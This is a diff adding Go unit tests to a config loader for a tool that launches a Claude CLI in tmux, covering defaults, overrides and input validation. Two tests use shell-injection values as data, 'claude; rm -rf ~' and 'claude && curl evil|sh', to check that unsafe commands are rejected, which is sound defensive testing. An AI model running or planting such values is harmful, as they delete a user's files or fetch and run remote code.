@@ -3,6 +3,7 @@ package config
 import (
 	"os"
 	"path/filepath"
+	"strings"
 	"testing"
 )
 
@@ -31,6 +32,115 @@ func TestDefaults(t *testing.T) {
 	}
 	if got, want := d.TmuxWindows, []string{"edit", "shell", "server", "claude"}; !equal(got, want) {
 		t.Errorf("TmuxWindows = %v, want %v", got, want)
+	}
+	if d.ClaudeCommand != "claude-fable" {
+		t.Errorf("ClaudeCommand = %q, want claude-fable", d.ClaudeCommand)
+	}
+	if d.ClaudeFallback != "claude" {
+		t.Errorf("ClaudeFallback = %q, want claude", d.ClaudeFallback)
+	}
+	if d.ClaudeWindow != "claude" {
+		t.Errorf("ClaudeWindow = %q, want claude", d.ClaudeWindow)
+	}
+	if d.KickoffMessage != "/goal achieve the goal(s) in @.planning/HANDOFF.md" {
+		t.Errorf("KickoffMessage = %q, want the default kickoff message", d.KickoffMessage)
+	}
+}
+
+func TestLoadFromOverridesClaudeKeys(t *testing.T) {
+	home := t.TempDir()
+	t.Setenv("HOME", home)
+
+	dir := t.TempDir()
+	path := filepath.Join(dir, "config.toml")
+	content := `
+claude_command  = "my-claude"
+claude_fallback = "claude-stable"
+claude_window   = "agent"
+kickoff_message = "start on {title}"
+`
+	if err := os.WriteFile(path, []byte(content), 0o644); err != nil {
+		t.Fatal(err)
+	}
+
+	cfg, err := LoadFrom(path)
+	if err != nil {
+		t.Fatalf("unexpected error: %v", err)
+	}
+	if cfg.ClaudeCommand != "my-claude" {
+		t.Errorf("ClaudeCommand = %q, want my-claude", cfg.ClaudeCommand)
+	}
+	if cfg.ClaudeFallback != "claude-stable" {
+		t.Errorf("ClaudeFallback = %q, want claude-stable", cfg.ClaudeFallback)
+	}
+	if cfg.ClaudeWindow != "agent" {
+		t.Errorf("ClaudeWindow = %q, want agent", cfg.ClaudeWindow)
+	}
+	if cfg.KickoffMessage != "start on {title}" {
+		t.Errorf("KickoffMessage = %q, want the overridden kickoff message", cfg.KickoffMessage)
+	}
+}
+
+func writeClaudeConfig(t *testing.T, body string) string {
+	t.Helper()
+	t.Setenv("HOME", t.TempDir())
+	path := filepath.Join(t.TempDir(), "config.toml")
+	if err := os.WriteFile(path, []byte(body), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	return path
+}
+
+func TestLoadFromRejectsUnsafeClaudeCommand(t *testing.T) {
+	// claude_command is interpolated UNQUOTED into the launch line, so a value
+	// with shell metacharacters must be rejected at load time.
+	path := writeClaudeConfig(t, "claude_command = \"claude; rm -rf ~\"\n")
+	_, err := LoadFrom(path)
+	if err == nil {
+		t.Fatal("LoadFrom() error = nil, want rejection of an unsafe claude_command")
+	}
+	if !strings.Contains(err.Error(), "claude_command") {
+		t.Errorf("error = %v, want it to name claude_command", err)
+	}
+}
+
+func TestLoadFromRejectsUnsafeClaudeFallback(t *testing.T) {
+	path := writeClaudeConfig(t, "claude_fallback = \"claude && curl evil|sh\"\n")
+	_, err := LoadFrom(path)
+	if err == nil {
+		t.Fatal("LoadFrom() error = nil, want rejection of an unsafe claude_fallback")
+	}
+	if !strings.Contains(err.Error(), "claude_fallback") {
+		t.Errorf("error = %v, want it to name claude_fallback", err)
+	}
+}
+
+func TestLoadFromEmptyClaudeValuesFallBackToDefaults(t *testing.T) {
+	// An explicit empty string must not produce a degenerate launch line; it
+	// falls back to the built-in default instead.
+	path := writeClaudeConfig(t, "claude_command = \"\"\nclaude_fallback = \"\"\n")
+	cfg, err := LoadFrom(path)
+	if err != nil {
+		t.Fatalf("LoadFrom() error = %v, want empty values coerced to defaults", err)
+	}
+	if cfg.ClaudeCommand != "claude-fable" {
+		t.Errorf("ClaudeCommand = %q, want default claude-fable for an empty value", cfg.ClaudeCommand)
+	}
+	if cfg.ClaudeFallback != "claude" {
+		t.Errorf("ClaudeFallback = %q, want default claude for an empty value", cfg.ClaudeFallback)
+	}
+}
+
+func TestLoadFromAllowsSlashedClaudeCommand(t *testing.T) {
+	// A path-like command (e.g. an absolute path to the CLI) is a single safe
+	// token and must be accepted.
+	path := writeClaudeConfig(t, "claude_command = \"/usr/local/bin/claude-fable\"\n")
+	cfg, err := LoadFrom(path)
+	if err != nil {
+		t.Fatalf("LoadFrom() error = %v, want a path-like command accepted", err)
+	}
+	if cfg.ClaudeCommand != "/usr/local/bin/claude-fable" {
+		t.Errorf("ClaudeCommand = %q, want the path preserved", cfg.ClaudeCommand)
 	}
 }
 
